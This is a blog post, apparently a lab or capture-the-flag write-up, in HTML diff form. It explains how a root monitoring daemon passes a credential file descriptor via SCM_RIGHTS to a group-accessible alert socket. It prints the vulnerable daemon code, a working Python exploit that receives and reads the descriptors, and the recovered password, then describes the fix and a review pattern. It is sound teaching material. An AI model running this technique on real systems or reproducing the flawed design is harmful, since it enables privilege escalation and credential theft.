@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>The Daemon That Handed Me Root — Writing</title>
+    <meta name="description" content="How SCM_RIGHTS file descriptor passing creates a privilege escalation primitive when a security monitor sends evidence to whoever triggered the alert.">
+    <meta name="robots" content="index, follow">
+    <link rel="icon" type="image/png" href="/favicon.png">
+    <link rel="stylesheet" href="/inter-font.css">
+    <link rel="stylesheet" href="/fontawesome.css">
+    <link rel="stylesheet" href="../style.css">
+</head>
+<body>
+
+    <nav class="nav">
+        <a href="/blog/" class="nav-back"><i class="fas fa-arrow-left"></i> Writing</a>
+        <span class="nav-title">The Daemon That Handed Me Root</span>
+        <span></span>
+    </nav>
+
+    <div class="post-page">
+
+        <header class="post-header">
+            <div class="post-header-meta">
+                <span class="post-date">November 2025</span>
+                <span class="post-header-sep">·</span>
+                <span class="post-tag">Linux</span>
+                <span class="post-tag">Privesc</span>
+            </div>
+            <h1 class="post-title">The Daemon That Handed Me Root</h1>
+            <p class="post-lede">A security monitoring daemon that detected my intrusion and then sent me the credentials I needed to finish it. This is the story of how <code>SCM_RIGHTS</code> turns "send forensic evidence to the alert channel" into a privilege escalation primitive.</p>
+        </header>
+
+        <div class="post-body">
+
+            <p>When I found the <code>paperwork-daemon</code> process running as root, the description was almost too good to be true: an intrusion detection daemon that watched for PJL filesystem commands in a printer log and fired an alert when it spotted them. I had already used those exact commands to traverse out of the printer's sandbox. The detector had seen me. I just hadn't noticed it yet.</p>
+
+            <p>The alert mechanism is where it gets interesting.</p>
+
+            <h2>What SCM_RIGHTS Does</h2>
+
+            <p>Unix domain sockets support a feature called ancillary data — extra information attached to a message that isn't part of the message payload. One type of ancillary data, <code>SCM_RIGHTS</code>, lets a process pass open file descriptors to another process over a socket. The kernel duplicates the descriptor into the receiving process, with all the same permissions the sender had. Crucially, it doesn't re-check whether the receiver is <em>allowed</em> to open that file — it just hands over a working fd.</p>
+
+            <p>This is the intended behavior. It's useful for privilege separation: a privileged parent opens a file, passes the descriptor to a less-privileged child, and the child can read it without ever needing permission to open the path itself. The design is sound. The danger is in how you decide <em>who</em> gets to receive.</p>
+
+            <h2>The Flaw in the Daemon</h2>
+
+            <p>Here's the relevant section of <code>paperwork-daemon</code>, recovered from the process:</p>
+
+            <pre><code># At startup, as root:
+admin_fd = os.open("/etc/paperwork/admin_pins.conf", os.O_RDONLY)
+
+def scan_for_malice():
+    with open(LOG_PATH, 'r') as f:
+        content = f.read().upper()
+        if any(t in content for t in ["FSQUERY", "FSUPLOAD", "FSDOWNLOAD"]):
+            return True
+    return False
+
+def trigger_lockdown(conn):
+    log_fd = os.open(LOG_PATH, os.O_RDONLY)
+    evidence_bundle = array.array("i", [log_fd, admin_fd])
+    conn.sendmsg(
+        [b"ALERT: SECURITY_VIOLATION"],
+        [(socket.SOL_SOCKET, socket.SCM_RIGHTS, evidence_bundle)]
+    )</code></pre>
+
+            <p>The daemon opens <code>admin_pins.conf</code> at startup and holds that fd for the entire lifetime of the process. When it detects suspicious activity, it bundles the log file and the credential file together as "evidence" and sends them — including the root-held fd — to whoever is on the other end of the management socket.</p>
+
+            <p>The management socket is <code>/run/paperwork/mgmt.sock</code>, <code>chmod 0660</code>, owned by the <code>archivist</code> group. Any process running as <code>archivist</code> can connect. I was running as <code>archivist</code>.</p>
+
+            <p>The intent was clearly: "when we detect an attack, send evidence to the security team." The oversight was: the security team connects to the same socket the attacker can reach.</p>
+
+            <h2>Receiving the Descriptors</h2>
+
+            <p>The trigger condition was already met — my PJL traversal from earlier had left <code>FSUPLOAD</code> and <code>FSDOWNLOAD</code> strings in the printer log. As soon as I connected to the socket, the daemon fired the lockdown immediately:</p>
+
+            <pre><code>import socket, array, os
+
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.connect("/run/paperwork/mgmt.sock")
+
+fds = array.array("i")
+msg, ancdata, flags, addr = s.recvmsg(4096, socket.CMSG_SPACE(2 * 4))
+
+for level, cmsg_type, data in ancdata:
+    if level == socket.SOL_SOCKET and cmsg_type == socket.SCM_RIGHTS:
+        fds.frombytes(data[:len(data) - (len(data) % fds.itemsize)])
+
+for fd in fds:
+    print(os.pread(fd, 4096, 0).decode(errors="ignore"))</code></pre>
+
+            <p>Two file descriptors. The first was the printer log — not useful. The second was <code>admin_pins.conf</code>:</p>
+
+            <pre><code>ADMIN_PASSWORD=ApparelMortuaryCedar22</code></pre>
+
+            <p>That was also the root account's system password. <code>su root</code>.</p>
+
+            <h2>Why This Is Hard to Spot in Review</h2>
+
+            <p>The individual pieces look reasonable in isolation. Opening a credential file at startup to avoid repeated disk access — fine. Sending forensic evidence to a management channel on alert — fine. Using <code>SCM_RIGHTS</code> to pass file descriptors — a legitimate and well-documented API.</p>
+
+            <p>The flaw only surfaces when you ask: who can connect to that management channel? In this case, the answer was "any process in the archivist group" — and the whole threat model involved an attacker who had already compromised the archivist context.</p>
+
+            <p>The fix is straightforward in principle: the alert channel needs to be a destination the attacker cannot reach. Write to a privileged-only socket, a log file owned by root, or push to an external endpoint. What it cannot be is a socket that the attacker's process is allowed to connect to — because the moment they trigger the detection, they receive everything you're sending as evidence.</p>
+
+            <blockquote>Detecting misuse and then handing the attacker the credentials they needed to finish the job is worse than not detecting at all. The alert became the attack surface.</blockquote>
+
+            <h2>The General Pattern</h2>
+
+            <p>This isn't unique to <code>SCM_RIGHTS</code>. Any mechanism where a privileged process sends sensitive data to a socket or pipe that an unprivileged user controls has the same shape. <code>SCM_RIGHTS</code> is just an unusually clean version of it because it bypasses filesystem permission checks entirely — there's no <em>path</em> you can lock down after the fact. Once the fd is in your process, you can read it.</p>
+
+            <p>The pattern to look for in code review: a long-lived privileged process that holds sensitive resources open, and an alert or reporting path that sends those resources (or references to them) to a channel whose receiver is not fully trusted. That channel might be a Unix socket, a named pipe, a shared memory region, or even just a log file group-readable by an account the attacker has compromised.</p>
+
+            <p>The monitoring daemon becomes the attack surface. It's a good one, because nobody audits the security tool for security bugs.</p>
+
+        </div>
+
+    </div>
+
+    <footer class="footer">
+        <span>© 2025 Dhruva Navin Chander</span>
+        <a href="/blog/" class="footer-link">All posts</a>
+    </footer>
+
+</body>
+</html>
